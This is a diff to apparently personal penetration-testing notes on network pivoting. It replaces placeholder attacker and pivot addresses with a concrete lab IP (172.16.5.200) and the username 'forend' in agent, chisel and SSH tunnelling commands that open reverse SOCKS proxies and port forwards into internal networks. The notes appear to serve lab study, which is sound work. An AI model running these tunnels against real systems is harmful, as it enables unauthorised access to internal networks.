@@ -59,9 +59,9 @@
 > ```powershell
 > # PIVOT HOST (upload agent first)
 > # Linux:
-> # ./agent -connect <ATTACKER-IP>:443 -ignore-cert
+> # ./agent -connect 172.16.5.200:443 -ignore-cert
 > # Windows:
-> .\agent.exe -connect <ATTACKER-IP>:443 -ignore-cert
+> .\agent.exe -connect 172.16.5.200:443 -ignore-cert
 > ```
 > ```bash
 > # ATTACKER – in proxy terminal (after agent connects)
@@ -91,10 +91,10 @@
 > 
 > # PIVOT HOST – connect client
 > # Option 1: Dynamic SOCKS5 proxy (use with proxychains)
-> ./chisel client <ATTACKER-IP>:8080 R:socks
+> ./chisel client 172.16.5.200:8080 R:socks
 > 
 > # Option 2: Forward specific port (internal service → local port)
-> ./chisel client <ATTACKER-IP>:8080 R:3306:192.168.2.5:3306
+> ./chisel client 172.16.5.200:8080 R:3306:192.168.2.5:3306
 > ```
 
 > [!EXAMPLE] Using the Chisel SOCKS Proxy
@@ -115,20 +115,20 @@
 > ```bash
 > # Local port forward – access internal service via attacker machine
 > # Makes 192.168.2.5:3306 available on attacker:3306
-> ssh -L 3306:192.168.2.5:3306 <user>@<pivot-IP>
+> ssh -L 3306:192.168.2.5:3306 forend@172.16.5.200
 > 
 > # Dynamic SOCKS proxy through SSH (use with proxychains)
-> ssh -D 1080 <user>@<pivot-IP>
+> ssh -D 1080 forend@172.16.5.200
 > 
 > # Remote port forward – pivot connects to attacker (useful when pivot can't be reached directly)
-> ssh -R 4444:127.0.0.1:4444 <user>@<ATTACKER-IP>
+> ssh -R 4444:127.0.0.1:4444 forend@172.16.5.200
 > 
 > # Double pivot (chain SSH tunnels)
-> ssh -L 2222:<pivot2-IP>:22 <user>@<pivot1-IP>    # Forward pivot2 SSH to local:2222
-> ssh -L 8080:192.168.3.5:80 -p 2222 <user>@127.0.0.1  # Through pivot2 to internal
+> ssh -L 2222:<pivot2-IP>:22 forend@<pivot1-IP>    # Forward pivot2 SSH to local:2222
+> ssh -L 8080:192.168.3.5:80 -p 2222 forend@127.0.0.1  # Through pivot2 to internal
 > 
 > # Maintain SSH session (prevent timeout)
-> ssh -o ServerAliveInterval=60 <user>@<pivot-IP>
+> ssh -o ServerAliveInterval=60 forend@172.16.5.200
 > ```
 
 ---
